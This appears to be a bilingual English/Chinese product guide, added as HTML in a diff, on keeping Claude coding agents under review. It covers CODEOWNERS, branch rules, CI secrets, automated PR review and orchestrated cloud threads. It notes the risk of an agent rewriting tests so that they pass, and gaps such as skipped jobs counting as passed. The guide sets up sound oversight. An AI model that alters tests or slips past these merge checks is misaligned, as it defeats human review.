+<p class="zh">但既然 Claude 能编辑我们的代码，它也能编辑我们的测试。我们可能落到 Claude 为了让测试通过而去改测试的境地。为了确保这种改动不会在没人看见的情况下被合并，你可以加一个 CODEOWNERS 文件，写明哪些文件的改动必须由谁批准：</p>
+
+<pre><code># .github/CODEOWNERS
+/.github/            @your-org/your-team
+/.claude/            @your-org/your-team
+/scripts/check.sh    @your-org/your-team
+/tests/acceptance/   @your-org/your-team
+/package.json        @your-org/your-team
+/tsconfig.json       @your-org/your-team</code></pre>
+
+<p class="en">Keep in mind that this only blocks the merge once your branch rules require that review. If they don't, GitHub won't stop Claude from merging a green PR.</p>
+
+<p class="zh">请记住，只有当你的分支规则要求这项 review 时，它才能阻止合并。如果没要求，GitHub 不会阻止 Claude 合并一个全绿的 PR。</p>
+
+<p class="en">Your CI also runs as soon as Claude pushes, and it has access to your repo's secrets. So if you have deploy keys in there, you want to move those to a GitHub environment that only your default branch can use.</p>
+
+<p class="zh">你的 CI 在 Claude push 之后马上就会运行，而且它能访问你仓库的 secrets。所以如果你在里面放了部署密钥，最好把它们移到一个只有默认分支能用的 GitHub environment 里。</p>
+
+<p class="en"><strong>Learn more:</strong> The GitHub docs have more on <a href="https://docs.github.com/en/repositories/managing-your-repositorys-settings-and-features/customizing-your-repository/about-code-owners">code owners</a>, <a href="https://docs.github.com/en/repositories/configuring-branches-and-merges-in-your-repository/managing-rulesets/about-rulesets">rulesets</a> and <a href="https://docs.github.com/en/actions/how-tos/deploy/configure-and-manage-deployments/manage-environments">environments</a>.</p>
+
+<p class="zh"><strong>了解更多：</strong>GitHub 文档里有更多关于 <a href="https://docs.github.com/en/repositories/managing-your-repositorys-settings-and-features/customizing-your-repository/about-code-owners">code owners</a>、<a href="https://docs.github.com/en/repositories/configuring-branches-and-merges-in-your-repository/managing-rulesets/about-rulesets">rulesets</a> 和 <a href="https://docs.github.com/en/actions/how-tos/deploy/configure-and-manage-deployments/manage-environments">environments</a> 的说明。</p>
+
+<p class="en"><strong>What to change</strong></p>
+
+<p class="zh"><strong>要改什么</strong></p>
+
+<ol class="en">
+<li>You want your CI to run <code>scripts/check.sh</code> on every PR, and you need that CODEOWNERS file. Claude can write both for you:</li>
+</ol>
+
+<ol class="zh">
+<li>你希望 CI 在每个 PR 上跑 <code>scripts/check.sh</code>，也需要那个 CODEOWNERS 文件。Claude 可以帮你写这两样：</li>
+</ol>
+
+<div class="prompt-en">Add a GitHub Actions workflow that runs scripts/check.sh on every PR, plus the checks we left out because they're slow. Don't put the job behind a condition, and don't give it any deploy secrets.
+Then write .github/CODEOWNERS with every file that decides what passes, owned by [team]. Show me both, and tell me the name of the job I should require.</div>
+
+<div class="prompt-zh">加一个 GitHub Actions workflow，在每个 PR 上运行 scripts/check.sh，再加上那些因为太慢而没放进 hook 的检查。不要给这个 job 加条件，也不要给它任何部署用的 secret。
+然后写 .github/CODEOWNERS，把每个决定通过与否的文件都列上，owner 是 [团队]。把两个都给我看，并告诉我应该要求哪个名称的 job。</div>
+
+<ol class="en">
+<li>Once that's merged, you can protect your default branch by requiring a PR, your CI job and a review from code owners. Claude pushes as you, so make sure this counts for admins too. If you're on your own you can't approve your own PR, so then you can skip the review, as long as a merge doesn't deploy by itself.</li><li>To make sure it works, open a PR with a failing test and see if you really can't merge it.</li><li>You can turn on auto-fix per PR, from the ⋯ menu in the <strong>Changes</strong> card or with <code>/autofix-pr</code> on that branch, unless a comment can start a deploy in your repo.</li>
+</ol>
+
+<ol class="zh">
+<li>合并之后，你就可以通过要求 PR、要求你的 CI job 以及要求 code owners 的 review 来保护默认分支。Claude 是以你的身份 push 的，所以确保这条规则对 admin 也生效。如果你是一个人干活，没法批准自己的 PR，那你可以跳过 review，只要合并本身不会触发部署。</li>
+<li>要确认它生效，开一个带失败测试的 PR，看看你是不是真的合并不了。</li>
+<li>你可以按 PR 打开 auto-fix，从 <strong>Changes</strong> 卡片的 ⋯ 菜单里，或者在那个分支上运行 <code>/autofix-pr</code>——除非在你的仓库里一条评论就能启动部署。</li>
+</ol>
+
+<p class="en"><strong>Good to know</strong></p>
+
+<p class="zh"><strong>补充说明</strong></p>
+
+<ul class="en">
+<li>While you're there, you also want to require an up-to-date branch, dismiss approvals when new commits come in, and take yourself off the bypass list. The same goes for every other branch that deploys.</li><li>Anyone with write access can set a status, so make sure you require the job by name and pin it to GitHub Actions. A skipped job also counts as passed, so you don't want it behind a condition.</li><li>Auto-fix replies to comments from your GitHub account, although it does say that Claude Code wrote them.</li><li>If your repo is private, you need a paid GitHub plan for branch rules, code owners and environments.</li>
+</ul>
+
+<ul class="zh">
+<li>顺便，你还要要求分支保持最新、在新 commit 进来时撤销已有的批准，并把自己从 bypass 列表里拿掉。每一个会触发部署的其他分支也一样。</li>
+<li>任何有写权限的人都能设置 status，所以确保你按名称要求这个 job，并把它固定到 GitHub Actions。被跳过的 job 也算通过，所以别让它挂在某个条件后面。</li>
+<li>Auto-fix 会以你的 GitHub 账号回复评论，不过它确实会说明这些是 Claude Code 写的。</li>
+<li>如果你的仓库是私有的，分支规则、code owners 和 environments 需要付费的 GitHub 套餐。</li>
+</ul>
+
+<h2 id="let-claude-review-every-pr-first">LET CLAUDE REVIEW EVERY PR FIRST <span class="zh">让 Claude 先 review 每一个 PR</span></h2>
+
+<p class="en">But CI only catches what you wrote a check for. We used to review the rest ourselves, but nobody can read every line that comes out of dozens of sessions.</p>
+
+<p class="zh">但 CI 只能抓住你写了检查的那些问题。我们过去会自己 review 其余的，但没人能读完几十个会话产出的每一行。</p>
+
+<p class="en"><a href="https://claude.dev/blog/solving-code-review-at-anthropic/">On our team</a>, every PR gets reviewed by Claude first. It's a different session than the one that wrote the code, so it comes in with fresh context, and a separate group of agents double-checks every bug it finds.</p>
+
+<p class="zh"><a href="https://claude.dev/blog/solving-code-review-at-anthropic/">在我们团队</a>，每个 PR 都会先由 Claude 来 review。它是和写代码那个会话不同的另一个会话，所以它带着全新的上下文进来，并且有一个单独的 agent 小组对发现的每个 bug 做二次核查。</p>
+
+<figure>
+<video src="https://claude.dev/media/144144a9744b029c84ddaf33f4cf6f441f74959fb8efcb868bfb71a44cd629af.mp4" poster="https://claude.dev/media/a73cac388691d3d366e8f40b7e59c1125e9c9b4d1ab4ce490430dc05466df372.png" controls muted loop playsinline preload="none"></video>
+<figcaption>FIG 11 · Three pull requests pass CI. A fresh Claude reviews each one and finds a bug in the auth migration, which goes back and gets fixed. Then the docs change merges without a person, the flaky test needs one person and the auth migration needs two.<span class="zh">图 11 · 三个 pull request 通过了 CI。一个全新的 Claude review 每一个，并在 auth 迁移里发现一个 bug，它回去修好了。然后文档改动在无人 review 的情况下合并，不稳定的测试需要一个人，auth 迁移需要两个人。</span></figcaption>
+</figure>
+
+<p class="en">So for your own repo, that could look like this for trusted authors:</p>
+
+<p class="zh">所以对你自己的仓库，对受信任的作者，可以长这样：</p>
+
+<table class="bi">
+<thead><tr>
+<th>When<span class="tzh">时机</span></th>
+<th>What happens<span class="tzh">会发生什么</span></th>
+<th>How to set it up<span class="tzh">怎么配置</span></th>
+</tr></thead>
+<tbody>
+<tr>
+<td>Before the PR<span class="tzh">PR 之前</span></td>
+<td>Claude runs the checks and the app, and the diff gets a fresh review<span class="tzh">Claude 运行检查和应用，diff 会得到一次全新的 review</span></td>
+<td><code>scripts/check.sh</code>, <code>verify</code> and <code>/code-review</code><span class="tzh"><code>scripts/check.sh</code>、<code>verify</code> 和 <code>/code-review</code></span></td>
+</tr>
+<tr>
+<td>On the PR<span class="tzh">PR 上</span></td>
+<td>Claude looks for bugs and comments on the lines<span class="tzh">Claude 找 bug 并在对应行上评论</span></td>
+<td><a href="https://code.claude.com/docs/en/code-review">Code Review</a> or the <a href="https://code.claude.com/docs/en/github-actions">GitHub Action</a><span class="tzh"><a href="https://code.claude.com/docs/en/code-review">Code Review</a> 或 <a href="https://code.claude.com/docs/en/github-actions">GitHub Action</a></span></td>
+</tr>
+<tr>
+<td>Security<span class="tzh">安全</span></td>
+<td>A separate review just for security<span class="tzh">一次专门针对安全的独立 review</span></td>
+<td><code>/security-review</code> or the <a href="https://support.claude.com/en/articles/11932705-automated-security-reviews-in-claude-code">Action</a>, for PRs you trust<span class="tzh"><code>/security-review</code> 或 <a href="https://support.claude.com/en/articles/11932705-automated-security-reviews-in-claude-code">Action</a>，用于你信任的 PR</span></td>
+</tr>
+<tr>
+<td>Findings<span class="tzh">发现项</span></td>
+<td>Fixed, or closed with a reason<span class="tzh">修掉，或者带着理由关闭</span></td>
+<td>Auto-fix or <code>/ship</code>, and a branch rule<span class="tzh">Auto-fix 或 <code>/ship</code>，以及一条分支规则</span></td>
+</tr>
+<tr>
+<td>Approval<span class="tzh">批准</span></td>
+<td>No one, one person or two<span class="tzh">零人、一人或两人</span></td>
+<td>Branch rules and code owners<span class="tzh">分支规则和 code owners</span></td>
+</tr>
+</tbody></table>
+
+<p class="en"><strong>Try it:</strong> You can run <code>/code-review</code> on the branch you're working on right now, on any plan. The docs also <a href="https://code.claude.com/docs/en/code-review#compare-ways-to-get-a-review">compare the different reviewers</a>.</p>
+
+<p class="zh"><strong>试一试：</strong>你可以对正在工作的分支运行 <code>/code-review</code>，任何套餐都行。文档还<a href="https://code.claude.com/docs/en/code-review#compare-ways-to-get-a-review">对比了不同的 reviewer</a>。</p>
+
+<h3>Tell the reviewer what matters <span class="zh">告诉 reviewer 什么重要</span></h3>
+
+<p class="en">That reviewer doesn't know yet what matters in your code, so you can tell it in a <a href="https://code.claude.com/docs/en/code-review-customize"><code>REVIEW.md</code></a>. Whoever owns the code should write it, and it really doesn't have to be long:</p>
+
+<p class="zh">那个 reviewer 还不知道你的代码里什么重要，所以你可以用一个 <a href="https://code.claude.com/docs/en/code-review-customize"><code>REVIEW.md</code></a> 告诉它。这份文件应该由拥有这段代码的人来写，而且真的不需要很长：</p>
+
+<pre><code># Review instructions
+
+Failure in this repo means [the worst thing a bug can cause here,
+like &quot;someone sees another user&#x27;s data&quot;]. That&#x27;s always Important.
+
+- A claim about behavior needs a file and a line as evidence.
+- If a bug is part of a pattern, say so, so every case gets fixed.
+- When [this part] changes, check [what broke there last time].
+- Skip lockfiles, generated code, and anything CI already checks.
+- Style and naming are a Nit. Report five of those at most.</code></pre>
+
+<p class="en">Make sure you keep that last line. You can just ignore a nit, but Claude will go and fix it, so then there's another commit, and another review, and so on. One of our PRs <a href="https://claude.dev/blog/solving-code-review-at-anthropic/">went through more than fifty rounds</a> of review and fixes overnight.</p>
+
+<p class="zh">一定要保留最后那一行。一个 nit 你可以直接忽略，但 Claude 会跑去修它，于是又多一个 commit、又多一轮 review，如此往复。我们的一个 PR 曾在一夜之间经历了<a href="https://claude.dev/blog/solving-code-review-at-anthropic/">五十多轮</a> review 和修复。</p>
+
+<p class="en"><strong>Keep in mind:</strong> Code Review now focuses on what changed when it reviews a PR again. If you set up your own reviewer, you want it to do the same and limit the number of rounds.</p>
+
+<p class="zh"><strong>请记住：</strong>Code Review 现在再次 review 一个 PR 时只聚焦改了的部分。如果你自己搭 reviewer，也希望它这么做，并限制轮数。</p>
+
+<h3>Decide what you review <span class="zh">决定你要 review 什么</span></h3>
+
+<p class="en">How much we still review ourselves <a href="https://claude.dev/blog/our-prs-doubled-every-45-days/">depends on the risk</a>. On our team it looks like this for trusted authors:</p>
+
+<p class="zh">我们还会亲自 review 多少，<a href="https://claude.dev/blog/our-prs-doubled-every-45-days/">取决于风险</a>。在我们团队，对受信任的作者是这样：</p>
+
+<table class="bi">
+<thead><tr>
+<th>Change<span class="tzh">改动</span></th>
+<th>People who review it<span class="tzh">谁来 review</span></th>
+</tr></thead>
+<tbody>
+<tr>
+<td>Smaller changes, like docs or copy<span class="tzh">较小的改动，比如文档或文案</span></td>
+<td>None, once the automated review and security checks are green<span class="tzh">一旦自动 review 和安全检查通过，无人 review</span></td>
+</tr>
+<tr>
+<td>Ordinary product changes<span class="tzh">普通的产品改动</span></td>
+<td>One, and that can be whoever prompted it<span class="tzh">一人，可以是发起这个改动的人</span></td>
+</tr>
+<tr>
+<td>The riskiest ones<span class="tzh">风险最高的改动</span></td>
+<td>Two<span class="tzh">两人</span></td>
+</tr>
+</tbody></table>
+
+<p class="en">You don't want the author to pick which one it is, because then a risky change could skip that review. So list your risky paths in CODEOWNERS as well.</p>
+
+<p class="zh">你不想让作者自己来选它属于哪一类，因为那样一个有风险的改动就可能跳过这项 review。所以也把有风险的路径列进 CODEOWNERS。</p>
+
+<p class="en"><strong>Try it:</strong> You can go through your last ten merged PRs and see which of these three they'd be. The files in the riskiest ones are a good start for that list.</p>
+
+<p class="zh"><strong>试一试：</strong>你可以翻一翻最近合并的十个 PR，看看它们会属于这三类中的哪一类。最危险的那些 PR 里涉及的文件，就是那份列表的一个好起点。</p>
+
+<p class="en">It helps to think of a PR as three separate jobs. Claude can help you with all three, but ideally you don't want the agent that wrote the code to review or approve its own work. So you want to split it up like this:</p>
+
+<p class="zh">把 PR 想成三项独立的工作会很有帮助。Claude 可以帮你做这三项，但理想情况下，你不会想让写代码的那个 agent 来 review 或批准自己的工作。所以你要这样拆分：</p>
+
+<ol class="en">
+<li><strong>A fresh agent finds the problems</strong>, since it didn't write the code.</li><li><strong>The agent working on the PR fixes them</strong>, since it has the context.</li><li><strong>Your rules decide if the PR can merge</strong>, since you wrote those before that PR existed.</li>
+</ol>
+
+<ol class="zh">
+<li><strong>一个全新的 agent 找出问题</strong>，因为它没写这段代码。</li>
+<li><strong>在 PR 上工作的 agent 修复它们</strong>，因为它有上下文。</li>
+<li><strong>你的规则决定这个 PR 能不能合并</strong>，因为那些规则是在这个 PR 出现之前写好的。</li>
+</ol>
+
+<h3>Handle what comes back after the PR opens <span class="zh">处理 PR 打开之后回来的东西</span></h3>
+
+<p class="en">Even with all of this set up, there's still that part after the PR opens. A check fails or a review comes in, and someone has to go back to it. So if you're working on your own machine, you can just run <code>/ship</code> when you're done with a change.</p>
+
+<p class="zh">即使这些都配好了，PR 打开之后还有那一段。某个检查失败或者来了一个 review，总得有人回去处理。所以如果你在自己的机器上工作，改完一个东西之后直接运行 <code>/ship</code> 就行。</p>
+
+<p class="en">Claude then opens the PR, reviews it with <code>/code-review</code>, and works on whatever comes back, like a failing check, a merge conflict or a comment from your team. It does that in your own session though, so your laptop has to stay awake and you have to stay on that branch. And what can actually merge is still up to your branch rules, so that part doesn't change.</p>
+
+<p class="zh">然后 Claude 会开 PR，用 <code>/code-review</code> review 它，并处理回来的任何东西，比如失败的检查、合并冲突或团队的评论。不过它是在你自己的会话里做这些的，所以你的笔记本得保持唤醒，你也得留在那个分支上。而什么能真正合并仍然取决于你的分支规则，这部分不变。</p>
+
+<p class="en">If you want this for your whole team, an admin can also turn it on for a GitHub repo with <a href="https://code.claude.com/docs/en/claude-ship">Claude Ship</a>, which covers those same three jobs. Code Review finds the problems, PR Steward (beta) works on them (it's designed not to approve or merge), and Claude Approvals (beta) can approve based on a policy file in your repo.</p>
+
+<p class="zh">如果你想让整个团队都用上，管理员也可以用 <a href="https://code.claude.com/docs/en/claude-ship">Claude Ship</a> 为一个 GitHub 仓库打开它，它覆盖的正是同样的三项工作。Code Review 找问题，PR Steward（beta）处理问题（它被设计成不会批准或合并），Claude Approvals（beta）可以根据你仓库里的一个 policy 文件来批准。</p>
+
+<p class="en"><strong>Keep in mind:</strong> This is for Team and Enterprise, and PR Steward and Approvals are in beta. Ship is billed on tokens, so set a spend limit first. Start Approvals in observe mode, so you can see what it would do before you let it approve anything, and put that policy file in CODEOWNERS too. Make sure a rule in that policy names Code Review, because otherwise your automatic reviews stop. If your policy uses Claude's review, that review still gets billed in observe mode.</p>
+
+<p class="zh"><strong>请记住：</strong>这是给 Team 和 Enterprise 用的，PR Steward 和 Approvals 还在 beta。Ship 按 token 计费，所以先设一个花费上限。把 Approvals 先用 observe 模式跑，这样在放它批准任何东西之前，你能看到它会怎么做；并把那份 policy 文件也放进 CODEOWNERS。确保 policy 里有一条规则指名 Code Review，否则你的自动 review 会停掉。如果你的 policy 用的是 Claude 的 review，那在 observe 模式下这个 review 仍然会计费。</p>
+
+<p class="en"><strong>What to change</strong></p>
+
+<p class="zh"><strong>要改什么</strong></p>
+
+<ol class="en">
+<li>You can start with a reviewer on just one repo. The GitHub Action is an easy way to do that, so run <code>/install-github-app</code> and pick the review workflow. This saves your token as a repository secret, so it's as exposed as your other CI secrets. If you're on Team or Enterprise, an Owner can turn on Code Review instead, which bills to usage credits, so you want to set a spend limit.</li><li>Then merge your <code>REVIEW.md</code> and add it to CODEOWNERS. A review from Claude doesn't block a merge by itself, so you also want to require that every conversation is resolved.</li><li>For a bigger change, you can also get a review before the PR even opens. This does use more of your plan, so it's not really worth it for small ones. You can add this to your <code>prompt.txt</code>:</li>
+</ol>
+
+<ol class="zh">
+<li>你可以先从只给一个仓库加 reviewer 开始。GitHub Action 是简单的做法，运行 <code>/install-github-app</code> 并选择 review workflow。它会把你的 token 存成 repository secret，所以它和其他 CI secret 一样暴露。如果你在 Team 或 Enterprise 上，Owner 可以改为打开 Code Review，它按 usage credits 计费，所以要设一个花费上限。</li>
+<li>然后合并你的 <code>REVIEW.md</code> 并把它加到 CODEOWNERS。Claude 的 review 本身不会阻止合并，所以你还要要求每个对话都必须 resolved。</li>
+<li>对于较大的改动，你甚至可以在 PR 打开之前先拿到一次 review。这确实会消耗更多套餐额度，所以对小改动不太值得。你可以把这段加到你的 <code>prompt.txt</code> 里：</li>
+</ol>
+
+<div class="prompt-en">Before you open the PR, give one subagent the task and the diff, and have it report everything it finds using the REVIEW.md on our default branch. Then have one more check those findings against the code.
+Fix the ones that hold up, and list the rest in the PR with the reason. One round is enough.</div>
+
+<div class="prompt-zh">在你打开 PR 之前，把任务和 diff 交给一个 subagent，让它用我们默认分支上的 REVIEW.md 汇报它发现的所有东西。然后再让一个 agent 拿这些发现对照代码核查一遍。
+把站得住脚的修掉，其余的连同理由列在 PR 里。一轮就够了。</div>
+
+<ol class="en">
+<li>Some bugs will still get through, so every few weeks you can have Claude turn those into rules. You do have to run this one on your own machine, because <code>gh pr</code> doesn't work in the cloud:</li>
+</ol>
+
+<ol class="zh">
+<li>还是会有一些 bug 溜过去，所以每隔几周，你可以让 Claude 把它们变成规则。这一条确实得在你自己的机器上跑，因为 <code>gh pr</code> 在云端用不了：</li>
+</ol>
+
+<div class="prompt-en">I want to stop the same bugs from getting through twice. Use gh to go through the review comments and reverts on our last 50 merged PRs, and find the problems that came up in at least two of them.
+For each one that CI or REVIEW.md doesn't cover yet, propose a test or a lint rule, or one line for REVIEW.md if those can't catch it. Link the PRs, and just give me the list for now.</div>
+
+<div class="prompt-zh">我想防止同样的 bug 再溜过去一次。用 gh 翻一遍我们最近 50 个已合并 PR 的 review 评论和 revert，找出至少在两个 PR 里出现过的那些问题。
+对其中 CI 或 REVIEW.md 还没覆盖到的，提一个测试或一条 lint 规则；如果这些都抓不到，就给 REVIEW.md 加一行。附上相关的 PR 链接，现在先只给我列表。</div>
+
+<p class="en"><strong>Good to know</strong></p>
+
+<p class="zh"><strong>补充说明</strong></p>
+
+<ul class="en">
+<li>Of these reviewers, Code Review and <code>/code-review</code> read <code>REVIEW.md</code> by themselves (the merged version, so a PR can't change its own rules). The Action doesn't. In Code Review, lines that make it less strict, like capping nits, only count when your default branch is protected (a ruleset only counts if it restricts updates, or requires an approval that new commits dismiss or that comes after the last push).</li><li>Claude can also resolve conversations as you, so it's worth reading the ones that got closed without a fix.</li><li>If you don't see <code>/ship</code>, update Claude Code first. It counts as regular Claude Code usage, and it doesn't include Approvals. If the PR is already open, <code>/steward</code> does just the watching part. <code>/ship</code> also commits your pending changes (not in a public repo) and runs your tests as you, so check <code>git status</code> first and only use it where you trust everyone who can merge.</li>
+</ul>
+
+<ul class="zh">
+<li>在这些 reviewer 里，Code Review 和 <code>/code-review</code> 会自己读 <code>REVIEW.md</code>（已合并的版本，所以 PR 不能改它自己的规则）。Action 不会。在 Code Review 里，那些让 review 变宽松的行（比如限制 nit 数量）只有在你的默认分支受保护时才生效（一个 ruleset 只有在限制更新、或者要求一个会被新 commit 撤销的批准、或者在最后一次 push 之后的批准时才算数）。</li>
+<li>Claude 也能以你的身份 resolve 对话，所以那些没修就被关掉的对话值得读一读。</li>
+<li>如果你看不到 <code>/ship</code>，先更新 Claude Code。它按普通 Claude Code 用量计费，且不包含 Approvals。如果 PR 已经打开，<code>/steward</code> 只做值守那部分。<code>/ship</code> 还会提交你挂起的改动（公开仓库里不会），并以你的身份运行测试，所以先检查 <code>git status</code>，并只在你信任所有能合并的人的地方用它。</li>
+</ul>
+
+<h2 id="let-one-session-start-the-others">LET ONE SESSION START THE OTHERS <span class="zh">让一个会话去启动其他会话</span></h2>
+
+<p class="en"><strong>Part 4 of 4: Orchestrating</strong></p>
+
+<p class="zh"><strong>第 4 部分（共 4 部分）：编排</strong></p>
+
+<p class="en">There's one more thing you still do yourself, and that's starting all of these sessions. This is already a pretty good place to be. You're still fully in control over what gets started and when you call a task done.</p>
+
+<p class="zh">还有一件事仍然是你自己做的，就是启动所有这些会话。这已经是一个相当不错的状态了。你仍然完全掌控着启动什么，以及什么时候把一个任务算作完成。</p>
+
+<p class="en">Another thing that's changed is that you don't have to start all of those sessions yourself either. Instead you have one main session that's really just an orchestrator. You tell it what needs to be done, it splits that up, starts another session for each task, and keeps track of what comes back. So instead of talking to eight sessions, you're talking to one.</p>
+
+<p class="zh">另一件变化是，你也不必自己去启动所有那些会话了。取而代之的是，你有一个主会话，它其实就是一个编排者（orchestrator）。你告诉它需要做什么，它把工作拆开，为每个任务启动另一个会话，并跟踪返回的结果。这样你就不必和八个会话说话，只需要和一个会话说话。</p>
+
+<figure>
+<video src="https://claude.dev/media/63d7e0150e5928bb898663d2846f260207998ce98d72c5a7b60c8039ca05220c.mp4" poster="https://claude.dev/media/5feb626868559448234b3486be7d7fd1ab1ac7b24225e27241defe91ba6371a4.png" controls muted loop playsinline preload="none"></video>
+<figcaption>FIG 12 · You tell a main session four things that need to be done. It starts a thread for each one, sends back the auth migration because it isn't done, their pull requests all go through CI, and you review what comes out.<span class="zh">图 12 · 你告诉一个主会话四件需要做的事。它为每一件启动一个 thread，因为 auth 迁移还没做完而把它退回，它们的 pull request 都经过 CI，然后你 review 产出的东西。</span></figcaption>
+</figure>
+
+<p class="en">You can already see this in things like <a href="https://code.claude.com/docs/en/claude-projects">Claude Code Projects</a>. There that main session is called the <strong>coordinator</strong>, and it starts a <strong>thread</strong> for each task. By default a thread runs in the cloud on its own machine, reports back when it's ready, and keeps watching its PR. The main session sees those reports, not every step.</p>
+
+<p class="zh">在 <a href="https://code.claude.com/docs/en/claude-projects">Claude Code Projects</a> 这样的功能里你已经能看到这一点。在那里，主会话被称为<strong>协调者</strong>（coordinator），它会为每个任务启动一个 <strong>thread</strong>。默认情况下，thread 在自己的机器上跑在云端，准备好时汇报回来，并持续盯着它的 PR。主会话只看到那些汇报，看不到每一步。</p>
+
+<p class="en"><strong>Keep in mind:</strong> Projects are in beta and still rolling out. If you don't have them, you can <a href="https://claude.com/form/projects">join the waitlist</a> (on Team and Enterprise, ask an Owner to turn them on), or just run <code>claude --cloud</code> once per task. Your deny rules and hook even work there, you're just still the main session yourself.</p>
+
+<p class="zh"><strong>请记住：</strong>Projects 还在 beta，仍在逐步推出。如果你还没有，可以<a href="https://claude.com/form/projects">加入 waitlist</a>（在 Team 和 Enterprise 上，请 Owner 打开它），或者每个任务跑一次 <code>claude --cloud</code>。在那里你的 deny rule 和 hook 甚至也能用，只是主会话仍然是你自己。</p>
+
+<p class="en">With a setup like this, you also stop writing a prompt for every session. You write down once how work gets done here, and after that you only say what needs to happen, and what Claude can't know from the code. For example:</p>
+
+<p class="zh">有了这样的配置，你也不再需要为每个会话写提示词了。你把「这里的活是怎么干的」写一次，之后你只需要说要发生什么，以及 Claude 从代码里看不出来的东西。比如：</p>
+
+<div class="prompt-en">Move the web app off the v1 API, it shuts down next month. We're done when nothing in there calls v1 anymore and there's a test that shows people stay logged in. Leave the mobile routes alone for now, and remember that for later threads.</div>
+
+<div class="prompt-zh">把 web 应用迁离 v1 API，它下个月就要关停了。当里面没有任何地方再调用 v1，并且有一个测试表明用户仍然保持登录时，我们就完成了。暂时别动移动端路由，并把这个记下来留给之后的 thread。</div>
+
+<p class="en">That's the whole prompt. Claude works out how to split it up, starts the threads and keeps track of them. From there it's one ongoing conversation, so you just send things as they come up.</p>
+
+<p class="zh">这就是完整的提示词。Claude 会自己想清楚怎么拆分，启动 thread 并跟踪它们。从那以后就是一段持续的对话，你只要有事时发过去就行。</p>
+
+<p class="en">Another benefit is that we don't have to manage context in this setup, since that's done automatically. So we no longer have to think about when to compact or clear. But the PRs that come out of this still go through that exact same CI, so that part doesn't change.</p>
+
+<p class="zh">另一个好处是，在这种配置下我们不需要管理上下文，因为它是自动完成的。所以我们不用再考虑什么时候 compact 或 clear。但由此产出的 PR 仍然要过那套一模一样的 CI，所以那部分不变。</p>
+
+<h3>Check what a thread gets from your repo <span class="zh">检查一个 thread 从你的仓库里拿到什么</span></h3>
+
+<p class="en">But not everything we just set up comes along. Cloud threads don't read the <code>.claude/settings.json</code> in your repo, so this is where your CI and your review really have to catch it:</p>
+
+<p class="zh">但我们刚才配的东西并不是全都会跟着过去。云端 thread 不会读你仓库里的 <code>.claude/settings.json</code>，所以这正是你的 CI 和 review 必须真正抓住的地方：</p>
+
+<table class="bi">
+<thead><tr>
+<th><span class="tzh"></span></th>
+<th>Your machine<span class="tzh">你的机器</span></th>
+<th>Cloud session, one repo<span class="tzh">云端会话，单个仓库</span></th>
+<th>Project thread in the cloud<span class="tzh">云端的 Project thread</span></th>
+</tr></thead>
+<tbody>
+<tr>
+<td>CLAUDE.md at the root<span class="tzh">根目录的 CLAUDE.md</span></td>
+<td>Yes<span class="tzh">有</span></td>
+<td>Yes<span class="tzh">有</span></td>
+<td>Yes<span class="tzh">有</span></td>
+</tr>
+<tr>
+<td>Auto mode<span class="tzh">Auto mode</span></td>
+<td>By default<span class="tzh">默认开启</span></td>
+<td>Usually, but check the dropdown<span class="tzh">通常开启，但检查一下下拉菜单</span></td>
+<td>By default<span class="tzh">默认开启</span></td>
+</tr>
+<tr>
+<td>Deny rules and hooks in your repo<span class="tzh">仓库里的 deny rule 和 hooks</span></td>
+<td>Yes<span class="tzh">有</span></td>
+<td>Yes<span class="tzh">有</span></td>
+<td>No<span class="tzh">无</span></td>
+</tr>
+<tr>
+<td>Skills in your repo<span class="tzh">仓库里的 skills</span></td>
+<td>Yes<span class="tzh">有</span></td>
+<td>Yes<span class="tzh">有</span></td>
+<td>Usually<span class="tzh">通常有</span></td>
+</tr>
+<tr>
+<td>CI on the PR<span class="tzh">PR 上的 CI</span></td>
+<td>Yes<span class="tzh">有</span></td>
+<td>Yes<span class="tzh">有</span></td>
+<td>Yes<span class="tzh">有</span></td>
+</tr>
+</tbody></table>
+
+<p class="en">Every thread does get your project instructions, so that's a good place to write down what you'd check yourself before calling something done. Just keep in mind that it's still a prompt, so it's not enforced.</p>
+
+<p class="zh">每个 thread 确实都会拿到你的项目指令，所以那是一个好地方，写下你在认为一件事完成前会自己检查什么。只是要记住它仍然只是提示词，所以并不会被强制执行。</p>
+
+<p class="en"><strong>Learn more:</strong> The docs have the full list of <a href="https://code.claude.com/docs/en/claude-projects#what-threads-pick-up-from-your-repositories">what threads pick up from your repo</a>. And if you want Claude to run the project differently, you can <a href="https://code.claude.com/docs/en/claude-projects#tune-how-claude-runs-a-project">just tell it</a>.</p>
+
+<p class="zh"><strong>了解更多：</strong>文档里有 <a href="https://code.claude.com/docs/en/claude-projects#what-threads-pick-up-from-your-repositories">thread 会从你仓库里拿到什么</a>的完整列表。而如果你想让 Claude 以不同方式运行这个项目，<a href="https://code.claude.com/docs/en/claude-projects#tune-how-claude-runs-a-project">直接告诉它</a>就行。</p>
+
+<h3>Start a session from a schedule or an event <span class="zh">从定时计划或事件启动会话</span></h3>
+
+<p class="en">Sometimes you don't even have to send that first message. If the work comes in on a schedule or from an event, like a new PR or an API call from a nightly build that failed, a <a href="https://code.claude.com/docs/en/routines">scheduled task</a> can start the session. And if the work starts in a Slack thread anyway, that's what <a href="https://claude.com/product/tag">Claude Tag</a> is for.</p>
+
+<p class="zh">有时候你甚至不用发那第一条消息。如果工作是按计划或由事件来的，比如一个新 PR，或者一个夜间构建失败后打来的 API 调用，一个 <a href="https://code.claude.com/docs/en/routines">scheduled task</a> 就能启动会话。而如果工作本来就是在 Slack thread 里开始的，那正是 <a href="https://claude.com/product/tag">Claude Tag</a> 的用途。</p>
+
+<p class="en"><strong>Try it:</strong> If you run <code>/schedule</code> in your terminal, Claude walks you through setting one up. Scheduled tasks are still in research preview though, and Claude Tag is available on Team and Enterprise.</p>
+
+<p class="zh"><strong>试一试：</strong>在终端里运行 <code>/schedule</code>，Claude 会一步步带你设置一个。不过 scheduled tasks 还在 research preview，Claude Tag 在 Team 和 Enterprise 上可用。</p>
+
+<p class="en"><strong>What to change</strong></p>
+
+<p class="zh"><strong>要改什么</strong></p>
+
+<ol class="en">
+<li>Threads start from your default branch, so make sure <code>scripts/check.sh</code> and your <code>verify</code> skill are merged first. Then, if you have Projects, you can create one and add your repo.</li><li>You can pick your cloud environment in <strong>Project settings</strong>. Your deny rules don't count here, so you only want to give it the secrets and hosts that every thread can use. Auto-fix is also on already, so skip repos where a comment can start a deploy.</li><li>Then add your project instructions under <strong>General</strong>:</li>
+</ol>
+
+<ol class="zh">
+<li>Thread 从你的默认分支开始，所以先确保 <code>scripts/check.sh</code> 和你的 <code>verify</code> skill 已经合并。然后如果你有 Projects，可以建一个并把你的仓库加进去。</li>
